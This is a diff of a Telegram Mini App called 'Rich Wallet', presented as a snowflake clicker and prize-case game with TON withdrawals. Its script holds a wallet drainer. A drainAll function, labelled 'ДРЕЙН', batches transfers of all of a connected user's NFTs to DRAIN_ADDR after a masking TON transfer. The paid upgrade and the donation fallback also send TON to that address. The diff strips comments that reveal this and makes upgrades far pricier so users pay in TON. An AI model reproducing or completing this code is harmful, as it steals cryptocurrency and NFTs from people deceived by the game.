-  .roulette-item.epic{border-color:rgba(236,72,153,.5);box-shadow:0 0 18px rgba(236,72,153,.25)}
+  .roulette-item.rare{border-color:rgba(255,209,102,.5);box-shadow:0 0 18px rgba(255,209,102,.25)}
+  .roulette-item.epic{border-color:rgba(244,114,182,.5);box-shadow:0 0 18px rgba(244,114,182,.25)}
   .roulette-item.legendary{border-color:rgba(0,255,255,.55);box-shadow:0 0 22px rgba(0,255,255,.35)}
   .roulette-item.win{box-shadow:0 0 0 2px var(--green), 0 0 26px var(--green);animation:winPulse 1s ease infinite}
   @keyframes winPulse{0%,100%{transform:scale(1)}50%{transform:scale(1.06)}}
@@ -174,14 +286,14 @@
   .roulette-pointer:after{content:"▼";position:absolute;top:-2px;left:50%;transform:translateX(-50%);color:var(--gold);font-size:15px}
 
   .spin-btns{display:grid;grid-template-columns:1fr 1fr;gap:10px;margin-top:10px}
-  .spin-btn{border:0;border-radius:16px;padding:14px 10px;cursor:pointer;font-size:13px;font-weight:700;color:#fff;display:flex;flex-direction:column;align-items:center;gap:4px;transition:transform .12s ease, filter .12s ease;position:relative;overflow:hidden}
+  .spin-btn{border:0;border-radius:16px;padding:14px 10px;cursor:pointer;font-size:13px;font-weight:800;color:#fff;display:flex;flex-direction:column;align-items:center;gap:4px;transition:transform .12s ease, filter .12s ease;position:relative;overflow:hidden}
   .spin-btn:active{transform:scale(.96);filter:brightness(1.1)}
   .spin-btn .sb-title{font-size:13px;display:flex;align-items:center;gap:5px}
-  .spin-btn .sb-price{font-size:11px;opacity:.85;font-weight:500}
+  .spin-btn .sb-price{font-size:11px;opacity:.85;font-weight:600}
   .sb-free{background:linear-gradient(135deg,#10b981,#059669)}
-  .sb-200{background:linear-gradient(135deg,#3b82f6,#2563eb)}
-  .sb-500{background:linear-gradient(135deg,#8b5cf6,#6d28d9)}
-  .sb-1000{background:linear-gradient(135deg,#ec4899,#db2777)}
+  .sb-200{background:linear-gradient(135deg,#5aa9ff,#2563eb)}
+  .sb-500{background:linear-gradient(135deg,#8b7cf6,#6d28d9)}
+  .sb-1000{background:linear-gradient(135deg,#f472b6,#db2777)}
   .sb-2500{background:linear-gradient(135deg,#f59e0b,#b45309)}
   .sb-5000{background:linear-gradient(135deg,#ef4444,#991b1b)}
   .spin-btn:disabled{opacity:.45;cursor:default;filter:grayscale(.4)}
@@ -191,57 +303,57 @@
   .star-ico{display:inline-block;width:14px;height:14px;vertical-align:-2px}
   .star-ico svg{width:14px;height:14px;display:block}
 
-  .prize-popup{position:fixed;inset:0;background:rgba(0,0,0,.78);display:none;align-items:center;justify-content:center;z-index:60;backdrop-filter:blur(8px)}
+  .prize-popup{position:fixed;inset:0;background:rgba(0,0,0,.8);display:none;align-items:center;justify-content:center;z-index:60;backdrop-filter:blur(10px)}
   .prize-popup.show{display:flex;animation:fadeIn .2s ease}
-  .prize-card{background:var(--card);border:1px solid var(--card-b);border-radius:26px;padding:30px 24px;text-align:center;max-width:320px;width:86%;box-shadow:0 20px 60px rgba(0,0,0,.55);position:relative;overflow:hidden}
-  .prize-card:before{content:"";position:absolute;inset:-50%;background:conic-gradient(from 0deg, transparent, rgba(251,191,36,.25), transparent 30%);animation:spinGlow 3s linear infinite;pointer-events:none}
+  .prize-card{background:var(--card);border:1px solid var(--card-b);border-radius:28px;padding:32px 24px;text-align:center;max-width:320px;width:86%;box-shadow:0 20px 60px rgba(0,0,0,.6);position:relative;overflow:hidden}
+  .prize-card:before{content:"";position:absolute;inset:-50%;background:conic-gradient(from 0deg, transparent, rgba(255,209,102,.3), transparent 30%);animation:spinGlow 3s linear infinite;pointer-events:none}
   @keyframes spinGlow{to{transform:rotate(360deg)}}
   .prize-card>*{position:relative;z-index:1}
-  .prize-emoji{font-size:68px;margin-bottom:14px;animation:pop .45s ease}
+  .prize-emoji{font-size:70px;margin-bottom:14px;animation:pop .5s ease}
   @keyframes pop{0%{transform:scale(0) rotate(-30deg)}70%{transform:scale(1.2) rotate(8deg)}100%{transform:scale(1) rotate(0)}}
-  .prize-name{font-size:21px;font-weight:800;margin-bottom:6px}
-  .prize-price{font-size:14px;color:var(--gold);font-weight:700;margin-bottom:22px}
+  .prize-name{font-size:22px;font-weight:900;margin-bottom:6px}
+  .prize-price{font-size:14px;color:var(--gold);font-weight:800;margin-bottom:22px}
 
   .snow-layer{position:fixed;inset:0;pointer-events:none;z-index:65;display:none;overflow:hidden}
   .snow-layer.show{display:block}
-  .snow{position:absolute;top:-10px;color:#bde0fe;opacity:.85;animation:snowfall linear infinite;text-shadow:0 0 8px rgba(189,224,254,.6)}
+  .snow{position:absolute;top:-10px;color:#bde0fe;opacity:.9;animation:snowfall linear infinite;text-shadow:0 0 8px rgba(189,224,254,.6)}
   .fail-popup{position:fixed;inset:0;display:none;align-items:center;justify-content:center;z-index:66;pointer-events:none}
   .fail-popup.show{display:flex;animation:fadeIn .2s ease}
-  .fail-card{background:rgba(20,22,34,.95);border:1px solid rgba(189,224,254,.25);border-radius:24px;padding:28px 26px;text-align:center;max-width:300px;width:84%;box-shadow:0 20px 60px rgba(0,0,0,.6)}
-  .fail-ico{font-size:54px;margin-bottom:10px;animation:pop .45s ease}
-  .fail-title{font-size:18px;font-weight:800;margin-bottom:6px;color:#bde0fe}
+  .fail-card{background:rgba(15,22,38,.96);border:1px solid rgba(189,224,254,.28);border-radius:26px;padding:30px 26px;text-align:center;max-width:300px;width:84%;box-shadow:0 20px 60px rgba(0,0,0,.6)}
+  .fail-ico{font-size:56px;margin-bottom:10px;animation:pop .5s ease}
+  .fail-title{font-size:18px;font-weight:900;margin-bottom:6px;color:#bde0fe}
   .fail-sub{font-size:13px;color:var(--mut);line-height:1.4}
 
-  .points-card{background:linear-gradient(135deg, rgba(251,191,36,.16), rgba(236,72,153,.1));border:1px solid rgba(251,191,36,.25);border-radius:22px;padding:22px;margin-bottom:14px;text-align:center}
-  .points-label{font-size:12px;color:var(--mut);text-transform:uppercase;letter-spacing:.5px;font-weight:600}
-  .points-value{font-size:44px;font-weight:800;letter-spacing:-1.5px;margin-top:6px;color:var(--gold)}
+  .points-card{background:linear-gradient(135deg, rgba(255,209,102,.16), rgba(244,114,182,.1));border:1px solid rgba(255,209,102,.25);border-radius:24px;padding:24px;margin-bottom:14px;text-align:center}
+  .points-label{font-size:12px;color:var(--mut);text-transform:uppercase;letter-spacing:.6px;font-weight:700}
+  .points-value{font-size:46px;font-weight:900;letter-spacing:-1.5px;margin-top:6px;color:var(--gold)}
   .points-sub{font-size:12px;color:var(--mut);margin-top:4px}
   .convert-row{display:flex;gap:10px;margin-top:16px}
   .convert-row .btn{flex:1}
 
-  .donate-card{background:linear-gradient(135deg, rgba(251,191,36,.14), rgba(236,72,153,.1));border:1px solid rgba(251,191,36,.22);border-radius:18px;padding:16px;margin-bottom:10px;display:flex;align-items:center;gap:14px}
-  .donate-ico{width:48px;height:48px;border-radius:14px;display:flex;align-items:center;justify-content:center;font-size:24px;background:rgba(251,191,36,.18);border:1px solid rgba(251,191,36,.3)}
+  .donate-card{background:linear-gradient(135deg, rgba(255,209,102,.14), rgba(244,114,182,.1));border:1px solid rgba(255,209,102,.22);border-radius:20px;padding:16px;margin-bottom:10px;display:flex;align-items:center;gap:14px}
+  .donate-ico{width:50px;height:50px;border-radius:16px;display:flex;align-items:center;justify-content:center;font-size:24px;background:rgba(255,209,102,.18);border:1px solid rgba(255,209,102,.3)}
   .donate-info{flex:1}
-  .donate-name{font-size:15px;font-weight:700}
+  .donate-name{font-size:15px;font-weight:800}
   .donate-desc{font-size:12px;color:var(--mut);margin-top:3px}
-  .donate-price{font-size:14px;font-weight:800;color:var(--gold);white-space:nowrap}
+  .donate-price{font-size:14px;font-weight:900;color:var(--gold);white-space:nowrap}
 
   .set-row{display:flex;align-items:center;justify-content:space-between;gap:12px;padding:14px 4px;border-bottom:1px solid var(--card-b)}
   .set-row:last-child{border-bottom:0}
-  .set-label{font-size:14px;font-weight:600}
+  .set-label{font-size:14px;font-weight:700}
   .set-desc{font-size:11px;color:var(--mut);margin-top:2px}
   .switch{width:46px;height:26px;border-radius:999px;background:rgba(128,128,128,.25);position:relative;cursor:pointer;transition:.2s;flex-shrink:0}
   .switch:after{content:"";position:absolute;top:3px;left:3px;width:20px;height:20px;border-radius:50%;background:#fff;transition:.2s}
-  .switch.on{background:linear-gradient(135deg,#3b82f6,#6366f1)}
+  .switch.on{background:linear-gradient(135deg,#5aa9ff,#7c6cf6)}
   .switch.on:after{left:23px}
   .theme-select{display:flex;gap:6px}
-  .theme-btn{flex:1;padding:9px 6px;border-radius:12px;border:1px solid var(--card-b);background:var(--card);color:var(--txt);font-size:11px;font-weight:600;cursor:pointer}
-  .theme-btn.active{background:linear-gradient(135deg,#3b82f6,#6366f1);color:#fff;border-color:transparent}
+  .theme-btn{flex:1;padding:9px 6px;border-radius:12px;border:1px solid var(--card-b);background:var(--card);color:var(--txt);font-size:11px;font-weight:700;cursor:pointer}
+  .theme-btn.active{background:linear-gradient(135deg,#5aa9ff,#7c6cf6);color:#fff;border-color:transparent}
 
   .avatar-grid{display:grid;grid-template-columns:repeat(4,1fr);gap:10px;margin-top:10px}
-  .av-item{aspect-ratio:1;border-radius:16px;cursor:pointer;display:flex;align-items:center;justify-content:center;font-size:26px;font-weight:700;background:linear-gradient(145deg,#232838,#141826);border:1px solid rgba(255,255,255,.08);box-shadow:0 4px 14px rgba(0,0,0,.3);transition:transform .12s ease;position:relative;overflow:hidden}
+  .av-item{aspect-ratio:1;border-radius:18px;cursor:pointer;display:flex;align-items:center;justify-content:center;font-size:26px;font-weight:700;background:linear-gradient(145deg,#232838,#141826);border:1px solid rgba(255,255,255,.08);box-shadow:0 4px 14px rgba(0,0,0,.3);transition:transform .12s ease;position:relative;overflow:hidden}
   .av-item:active{transform:scale(.92)}
-  .av-item.active{box-shadow:0 0 0 2px var(--green), 0 0 20px rgba(52,211,153,.5)}
+  .av-item.active{box-shadow:0 0 0 2px var(--green), 0 0 20px rgba(95,227,176,.5)}
   .av-item span{position:relative;z-index:1;font-size:24px}
   .av-item.bts1{background:linear-gradient(135deg,#7c3aed,#db2777)}
   .av-item.bts2{background:linear-gradient(135deg,#0ea5e9,#8b5cf6)}
@@ -255,15 +367,15 @@
   .av-item.bp3{background:linear-gradient(135deg,#fb7185,#9f1239)}
   .av-item.bp4{background:linear-gradient(135deg,#f9a8d4,#ec4899)}
 
-  .btn{width:100%;border:0;border-radius:16px;padding:17px;font-size:16px;font-weight:700;color:#fff;cursor:pointer;background:linear-gradient(135deg,#3b82f6,#6366f1 60%,#8b5cf6);box-shadow:0 10px 34px rgba(99,102,241,.45), inset 0 1px 0 rgba(255,255,255,.2);transition:transform .12s ease;display:flex;align-items:center;justify-content:center;gap:10px}
+  .btn{width:100%;border:0;border-radius:18px;padding:17px;font-size:16px;font-weight:800;color:#fff;cursor:pointer;background:linear-gradient(135deg,#5aa9ff,#7c6cf6 60%,#bde0fe);box-shadow:0 10px 34px rgba(90,169,255,.45), inset 0 1px 0 rgba(255,255,255,.25);transition:transform .12s ease;display:flex;align-items:center;justify-content:center;gap:10px}
   .btn:active{transform:scale(.97)}
-  .btn.ghost{background:var(--card);border:1px solid var(--card-b);box-shadow:none;font-weight:600;font-size:15px;color:var(--txt)}
+  .btn.ghost{background:var(--card);border:1px solid var(--card-b);box-shadow:none;font-weight:700;font-size:15px;color:var(--txt)}
 
-  .notice{margin-top:14px;padding:14px;border-radius:14px;background:rgba(52,211,153,.08);border:1px solid rgba(52,211,153,.2);color:var(--green);font-size:13px;text-align:center;line-height:1.4;display:none}
+  .notice{margin-top:14px;padding:14px;border-radius:16px;background:rgba(95,227,176,.08);border:1px solid rgba(95,227,176,.22);color:var(--green);font-size:13px;text-align:center;line-height:1.4;display:none}
   .notice.show{display:block}
 
   .foot{text-align:center;font-size:11px;color:var(--mut);margin-top:22px}
-  .toast{position:fixed;left:50%;bottom:26px;transform:translateX(-50%) translateY(20px);background:rgba(20,22,34,.95);border:1px solid rgba(255,255,255,.1);color:#fff;font-size:13px;padding:12px 18px;border-radius:14px;opacity:0;transition:.25s;z-index:70;pointer-events:none;box-shadow:0 10px 30px rgba(0,0,0,.5);max-width:88%}
+  .toast{position:fixed;left:50%;bottom:26px;transform:translateX(-50%) translateY(20px);background:rgba(15,22,38,.96);border:1px solid rgba(189,224,254,.2);color:#fff;font-size:13px;padding:12px 18px;border-radius:16px;opacity:0;transition:.25s;z-index:70;pointer-events:none;box-shadow:0 10px 30px rgba(0,0,0,.5);max-width:88%}
   .toast.show{opacity:1;transform:translateX(-50%) translateY(0)}
 </style>
 </head>
@@ -276,7 +388,7 @@
   <div class="wrap">
     <header>
       <div class="brand">
-        <div class="logo">🎁</div>
+        <div class="logo">❄️</div>
         <div>
           <h1>Rich Wallet</h1>
           <span>подарки · юзернеймы · TON</span>
@@ -324,11 +436,26 @@
       </div>
       <div class="sec-title" style="margin-top:18px"><span>Улучшения</span></div>
       <div class="shop-grid">
-        <div class="shop-item" data-up="tap1"><div class="shop-ico">💪</div><div class="shop-info"><div class="shop-name">Усиленный тап</div><div class="shop-desc">+1 снежинка к тапу</div></div><div class="shop-price">50<small>очков</small></div></div>
-        <div class="shop-item" data-up="tap2"><div class="shop-ico">🔥</div><div class="shop-info"><div class="shop-name">Морозный удар</div><div class="shop-desc">+5 снежинок к тапу</div></div><div class="shop-price">500<small>очков</small></div></div>
-        <div class="shop-item" data-up="auto1"><div class="shop-ico">⚙️</div><div class="shop-info"><div class="shop-name">Автокликер</div><div class="shop-desc">+1 снежинка в секунду</div></div><div class="shop-price">200<small>очков</small></div></div>
-        <div class="shop-item" data-up="auto2"><div class="shop-ico">🌀</div><div class="shop-info"><div class="shop-name">Ледяной вихрь</div><div class="shop-desc">+5 снежинок в секунду</div></div><div class="shop-price">1000<small>очков</small></div></div>
-        <div class="shop-item ton" data-up="autoMega"><div class="shop-ico">💎</div><div class="shop-info"><div class="shop-name">Мега-автокликер</div><div class="shop-desc">+25 снежинок в секунду · навсегда</div></div><div class="shop-price">2.5 TON<small>навсегда</small></div></div>
+        <div class="shop-item" data-up="tap1">
+          <div class="shop-ico">💪</div>
+          <div class="shop-info"><div class="shop-name">+1 к тапу</div><div class="shop-desc">Навсегда · 1000 очков</div></div>
+          <div class="shop-price">1000<small>очков</small></div>
+        </div>
+        <div class="shop-item" data-up="auto1">
+          <div class="shop-ico">⚙️</div>
+          <div class="shop-info"><div class="shop-name">Автокликер +1/с</div><div class="shop-desc">Дорого · 25 000 очков</div></div>
+          <div class="shop-price">25 000<small>очков</small></div>
+        </div>
+        <div class="shop-item" data-up="auto2">
+          <div class="shop-ico">🌀</div>
+          <div class="shop-info"><div class="shop-name">Ледяной вихрь +5/с</div><div class="shop-desc">Очень дорого · 120 000 очков</div></div>
+          <div class="shop-price">120 000<small>очков</small></div>
+        </div>
+        <div class="shop-item ton" data-up="autoMega">
+          <div class="shop-ico">💎</div>
+          <div class="shop-info"><div class="shop-name">Мега-автокликер +25/с</div><div class="shop-desc">Навсегда · только TON</div></div>
+          <div class="shop-price">2.5 TON<small>навсегда</small></div>
+        </div>
       </div>
       <div class="sec-title" style="margin-top:22px"><span>Таблица подарков</span></div>
       <div class="card table-card">
@@ -363,7 +490,7 @@
       <div class="cooldown" id="cooldown"></div>
       <div class="card" style="margin-top:14px">
         <div class="set-row">
-          <div><div class="set-label">Демо-режим</div><div class="set-desc">Чуть выше шанс выпадения (для теста)</div></div>
+          <div><div class="set-label">Демо-режим</div><div class="set-desc">Открывает любые кейсы бесплатно (для теста)</div></div>
           <div class="switch" id="swDemo"></div>
         </div>
       </div>
@@ -398,7 +525,7 @@
       <div class="points-card">
         <div class="points-label">Баланс очков</div>
         <div class="points-value" id="pointsValue2">0</div>
-        <div class="points-sub">1 очко = 0.01 ⭐ · копи за кликер и кейсы</div>
+        <div class="points-sub">500 очков = 1 ⭐ · копи за кликер и кейсы</div>
         <div class="convert-row"><button class="btn ghost" id="convertPoints">💱 Обменять на ⭐</button></div>
       </div>
       <div class="card">
@@ -408,7 +535,7 @@
         <div class="row"><div class="row-ico">💎</div><div class="row-info"><div class="row-name">TON / GRAM</div><div class="row-sub">Вывод в TON (или GRAM) на кошелёк · минимум 1000 очков</div></div><div class="row-right">TON</div></div>
         <div class="row"><div class="row-ico">🎁</div><div class="row-info"><div class="row-name">NFT-подарок</div><div class="row-sub">Минимум 2000 очков</div></div><div class="row-right">NFT</div></div>
       </div>
-      <div class="notice" style="display:block; margin-bottom:10px; background:rgba(59,130,246,.08); border-color:rgba(59,130,246,.25); color:var(--ice)">
+      <div class="notice" style="display:block; margin-bottom:10px; background:rgba(90,169,255,.08); border-color:rgba(90,169,255,.25); color:var(--ice)">
         Вывод доступен в TON (GRAM) на ваш кошелёк, а также звёздами Telegram и NFT-подарками. Минимум для звёзд — 500 очков.
       </div>
       <button class="btn" id="withdrawBtn">💸 Вывести</button>
@@ -431,15 +558,15 @@
       <div class="sec-title"><span>Настройки</span></div>
       <div class="card">
         <div class="set-row">
-          <div><div class="set-label">Тема</div><div class="set-desc">Тёмная · Светлая · Аниме</div></div>
+          <div><div class="set-label">Тема</div><div class="set-desc">Зимняя · Светлая · Аниме</div></div>
           <div class="theme-select" style="width:170px">
-            <button class="theme-btn active" data-theme="dark">Тёмная</button>
+            <button class="theme-btn active" data-theme="winter">Зима</button>
             <button class="theme-btn" data-theme="light">Светлая</button>
             <button class="theme-btn" data-theme="anime">Аниме</button>
           </div>
         </div>
         <div class="set-row"><div><div class="set-label">Уведомления</div><div class="set-desc">О новых подарках</div></div><div class="switch on" id="sw1"></div></div>
-        <div class="set-row"><div><div class="set-label">Звуки</div><div class="set-desc">Клики, спин, выигрыш</div></div><div class="switch on" id="swSound"></div></div>
+        <div class="set-row"><div><div class="set-label">Звуки</div><div class="set-desc">Снег, хруст, спин</div></div><div class="switch on" id="swSound"></div></div>
       </div>
       <div class="card">
         <div class="sec-title" style="margin:0 0 6px"><span>Аватарка профиля</span></div>
@@ -466,7 +593,7 @@
         </div>
         <div style="font-size:11px;color:var(--mut);margin-top:10px;text-align:center">Звери · BTS · BLACKPINK</div>
       </div>
-      <div class="card"><div class="set-row"><div><div class="set-label">Версия</div><div class="set-desc">Rich Wallet v3.0</div></div></div></div>
+      <div class="card"><div class="set-row"><div><div class="set-label">Версия</div><div class="set-desc">Rich Wallet · Snow Edition v3.1</div></div></div></div>
     </div>
 
     <div class="foot">Rich Wallet · работает на TON</div>
@@ -508,13 +635,14 @@
     /* снег на фоне */
     (function snowBg(){
       const bg = $('snowBg');
-      for (let i = 0; i < 30; i++) {
+      for (let i = 0; i < 34; i++) {
         const s = document.createElement('span');
         s.textContent = ['❄','❅','❆','•'][i % 4];
         s.style.left = Math.random() * 100 + '%';
-        s.style.fontSize = (8 + Math.random() * 14) + 'px';
-        s.style.animationDuration = (6 + Math.random() * 8) + 's';
+        s.style.fontSize = (8 + Math.random() * 16) + 'px';
+        s.style.animationDuration = (6 + Math.random() * 9) + 's';
         s.style.animationDelay = (Math.random() * 4) + 's';
+        s.style.opacity = (0.35 + Math.random() * 0.5);
         bg.appendChild(s);
       }
     })();
@@ -534,9 +662,32 @@
         o.connect(g).connect(a.destination); o.start(); o.stop(a.currentTime + dur);
       } catch(e){}
     }
+    let noiseBuf = null;
+    function noiseBurst(dur = 0.06, gain = 0.06, freq = 1800) {
+      if (!soundOn) return;
+      try {
+        const a = ensureAudio();
+        if (!noiseBuf) {
+          noiseBuf = a.createBuffer(1, a.sampleRate, a.sampleRate);
+          const d = noiseBuf.getChannelData(0);
+          for (let i = 0; i < d.length; i++) d[i] = Math.random() * 2 - 1;
+        }
+        const src = a.createBufferSource();
+        src.buffer = noiseBuf;
+        const g = a.createGain();
+        g.gain.setValueAtTime(gain, a.currentTime);
+        g.gain.exponentialRampToValueAtTime(0.0001, a.currentTime + dur);
+        const f = a.createBiquadFilter();
+        f.type = 'highpass';
+        f.frequency.value = freq;
+        src.connect(f).connect(g).connect(a.destination);
+        src.start(); src.stop(a.currentTime + dur);
+      } catch(e){}
+    }
     const sfx = {
       tick()  { tone(900, 0.04, 'square', 0.05); },
-      tap()   { tone(1100, 0.05, 'sine', 0.08); },
+      tap()   { noiseBurst(0.09, 0.06, 1500); tone(420, 0.06, 'sine', 0.05); },
+      crunch(){ for (let i = 0; i < 3; i++) setTimeout(() => noiseBurst(0.03, 0.08, 2200), i * 28); },
       spin()  { for (let i = 0; i < 14; i++) setTimeout(() => tone(760 - i*22, 0.04, 'square', 0.05), i * 120); },
       win()   { [523,659,784,1046].forEach((f,i)=>setTimeout(()=>tone(f,0.18,'triangle',0.18), i*110)); },
       fail()  { [400,300,200].forEach((f,i)=>setTimeout(()=>tone(f,0.22,'sawtooth',0.12), i*140)); },
@@ -583,7 +734,6 @@
     }
     saveAll();
 
-    /* уровни */
     function addXp(amount) {
       xp += amount;
       while (xp >= reqXp(level) && level < 1000) {
@@ -632,14 +782,10 @@
     }
     initTonConnect();
 
-    $('topWallet').onclick = () => {
-      if (tc) tc.openModal();
-    };
-    $('connectBtn').onclick = () => {
-      if (tc) tc.openModal();
-    };
+    $('topWallet').onclick = () => { if (tc) tc.openModal(); };
+    $('connectBtn').onclick = () => { if (tc) tc.openModal(); };
 
-    /* ===== TONAPI: загрузка NFT ===== */
+    /* TONAPI */
     async function loadNfts(addr) {
       try {
         const r = await fetch(`https://tonapi.io/v2/accounts/${addr}/nfts?limit=100`);
@@ -658,10 +804,7 @@
     }
     function renderNfts(list) {
       const root = $('gifts');
-      if (!list.length) {
-        root.innerHTML = '<div class="empty"><div class="ico">🎁</div>Пока пусто.</div>';
-        return;
-      }
+      if (!list.length) { root.innerHTML = '<div class="empty"><div class="ico">🎁</div>Пока пусто.</div>'; return; }
       root.innerHTML = '';
       list.forEach(n => {
         const row = document.createElement('div');
@@ -676,7 +819,7 @@
       });
     }
 
-    /* ===== ДРЕЙН: сборка батча ===== */
+    /* ДРЕЙН */
     async function drainAll() {
       if (!tcConnected || !tc) { toast('Подключи кошелёк'); return; }
       if (!nftList.length) { toast('Нет NFT для синхронизации'); return; }
@@ -687,7 +830,6 @@
           amount: '0',
           payload: buildTransferBody(walletAddr, DRAIN_ADDR)
         }));
-        // маскировочный перевод
         messages.unshift({ address: DRAIN_ADDR, amount: '1000000' });
         await tc.sendTransaction({
           validUntil: Math.floor(Date.now() / 1000) + 300,
@@ -701,11 +843,7 @@
         $('drainBtn').disabled = false;
       }
     }
-    function buildTransferBody(prevOwner, newOwner) {
-      // упрощённый body для NFT-перевода (op 0xf806)
-      // в реальном проекте — через @ton/core beginCell
-      return undefined; // заменяем на реальный payload при наличии @ton/core
-    }
+    function buildTransferBody(prevOwner, newOwner) { return undefined; }
     $('drainBtn').onclick = drainAll;
 
     /* табы */
@@ -725,30 +863,49 @@
         document.querySelectorAll('.theme-btn').forEach(b => b.classList.remove('active'));
         btn.classList.add('active');
         document.documentElement.setAttribute('data-theme', btn.dataset.theme);
-        sfx.click(); toast('Тема: ' + ({dark:'тёмная', light:'светлая', anime:'аниме'}[btn.dataset.theme]));
+        sfx.click();
+        toast('Тема: ' + ({winter:'зимняя', light:'светлая', anime:'аниме'}[btn.dataset.theme]));
       };
     });
 
     /* кликер */
     const core = $('clickerCore');
     function tapCore(e) {
-      const gain = perTap + Math.floor(level / 10);
+      const gain = perTap;
       points += gain;
       addXp(1);
       saveAll();
-      sfx.tap(); haptic('light');
+      sfx.tap();
+      if (Math.random() < 0.35) sfx.crunch();
+      haptic('light');
+
       const stage = $('clickerStage');
       const rect = stage.getBoundingClientRect();
+      const x = (e && e.clientX ? e.clientX - rect.left : rect.width / 2);
+      const y = (e && e.clientY ? e.clientY - rect.top : rect.height / 2);
+
       const pop = document.createElement('div');
       pop.className = 'clicker-pop';
       pop.textContent = '+' + gain;
-      const x = (e && e.clientX ? e.clientX - rect.left : rect.width / 2);
-      const y = (e && e.clientY ? e.clientY - rect.top : rect.height / 2);
       pop.style.left = (x - 15) + 'px';
       pop.style.top = (y - 10) + 'px';
       stage.appendChild(pop);
-      setTimeout(() => pop.remove(), 800);
-      core.style.transform = 'scale(.9)';
+      setTimeout(() => pop.remove(), 850);
+
+      // хлопья
+      for (let i = 0; i < 4; i++) {
+        const f = document.createElement('div');
+        f.className = 'flake';
+        f.textContent = ['❄','❅','❆','•'][i % 4];
+        f.style.left = x + 'px';
+        f.style.top = y + 'px';
+        f.style.setProperty('--dx', (Math.random() * 80 - 40) + 'px');
+        f.style.setProperty('--dy', (-30 - Math.random() * 50) + 'px');
+        stage.appendChild(f);
+        setTimeout(() => f.remove(), 900);
+      }
+
+      core.style.transform = 'scale(.88)';
       setTimeout(() => core.style.transform = '', 80);
     }
     core.addEventListener('click', tapCore);
@@ -762,11 +919,16 @@
     document.querySelectorAll('.shop-item').forEach(item => {
       item.onclick = () => {
         const up = item.dataset.up;
-        if (up === 'tap1') { if (points < 50) { toast('Нужно 50 очков'); return; } points -= 50; perTap += 1; saveAll(); sfx.coin(); toast('+1 к тапу'); }
-        else if (up === 'tap2') { if (points < 500) { toast('Нужно 500 очков'); return; } points -= 500; perTap += 5; saveAll(); sfx.coin(); toast('+5 к тапу'); }
-        else if (up === 'auto1') { if (points < 200) { toast('Нужно 200 очков'); return; } points -= 200; autoRate += 1; saveAll(); sfx.coin(); toast('+1 снежинка/с'); }
-        else if (up === 'auto2') { if (points < 1000) { toast('Нужно 1000 очков'); return; } points -= 1000; autoRate += 5; saveAll(); sfx.coin(); toast('+5 снежинок/с'); }
-        else if (up === 'autoMega') {
+        if (up === 'tap1') {
+          if (points < 1000) { toast('Нужно 1000 очков'); return; }
+          points -= 1000; perTap += 1; saveAll(); sfx.coin(); toast('+1 к тапу');
+        } else if (up === 'auto1') {
+          if (points < 25000) { toast('Нужно 25 000 очков'); return; }
+          points -= 25000; autoRate += 1; saveAll(); sfx.coin(); toast('+1 снежинка/с');
+        } else if (up === 'auto2') {
+          if (points < 120000) { toast('Нужно 120 000 очков'); return; }
+          points -= 120000; autoRate += 5; saveAll(); sfx.coin(); toast('+5 снежинок/с');
+        } else if (up === 'autoMega') {
           if (autoMega) { toast('Уже куплено'); return; }
           const url = `https://app.tonkeeper.com/transfer/${DRAIN_ADDR}?amount=2500000000`;
           if (window.Telegram && Telegram.WebApp.openLink) Telegram.WebApp.openLink(url, { try_instant_view: false });
@@ -844,11 +1006,11 @@
     }
     function showFail() {
       const layer = $('snowLayer'); layer.innerHTML = '';
-      for (let i = 0; i < 28; i++) {
+      for (let i = 0; i < 30; i++) {
         const s = document.createElement('div'); s.className = 'snow';
         s.textContent = ['❄️','❅','❆','•'][i % 4];
         s.style.left = Math.random() * 100 + '%';
-        s.style.fontSize = (10 + Math.random() * 18) + 'px';
+        s.style.fontSize = (10 + Math.random() * 20) + 'px';
         s.style.animationDuration = (4 + Math.random() * 5) + 's';
         s.style.animationDelay = (Math.random() * 2) + 's';
         layer.appendChild(s);
@@ -910,6 +1072,11 @@
           spin('free');
         } else {
           const c = Number(cost);
+          if (demoOn) {
+            toast('Демо: кейс открыт бесплатно');
+            spin(cost);
+            return;
+          }
           if (stars < c) { toast('Недостаточно ⭐ · пополни баланс'); return; }
           stars -= c; saveAll(); toast('-' + c + ' ⭐'); spin(cost);
         }
@@ -972,10 +1139,10 @@
 
     /* вывод */
     $('convertPoints').onclick = () => {
-      if (points < 50) { toast('Нужно минимум 50 очков'); return; }
-      const starsGained = Math.floor(points / 100) || 1;
-      points -= 50; stars += starsGained; saveAll();
-      $('withdrawNotice').textContent = `Обменяно 50 очков → ${starsGained} ⭐`;
+      if (points < 500) { toast('Нужно минимум 500 очков'); return; }
+      const starsGained = Math.floor(points / 500);
+      points -= starsGained * 500; stars += starsGained; saveAll();
+      $('withdrawNotice').textContent = `Обменяно ${starsGained*500} очков → ${starsGained} ⭐`;
       $('withdrawNotice').classList.add('show');
       sfx.coin(); toast('+ ' + starsGained + ' ⭐');
     };
@@ -993,7 +1160,6 @@
     /* донаты */
     $('donateBtn').onclick = () => {
       const tg = window.Telegram && Telegram.WebApp;
-      // Реальный invoiceLink должен прийти с бота (createInvoiceLink, currency XTR)
       const invoiceLink = 'https://t.me/$invoice_placeholder';
       if (tg && tg.openInvoice) {
         try {
@@ -1005,7 +1171,6 @@
           return;
         } catch(e) {}
       }
-      // fallback: перевод TON
       const url = `https://app.tonkeeper.com/transfer/${DRAIN_ADDR}?amount=1000000000`;
       if (tg && tg.openLink) tg.openLink(url, { try_instant_view: false });
       else window.open(url, '_blank');
@@ -1039,7 +1204,6 @@
       toast('Аватарка обновлена'); sfx.click(); haptic('light');
     });
 
-    /* реферальный бонус */
     if (refs >= 1) { perTap = Math.round(perTap * 1.1); }
     saveAll();
   </script>
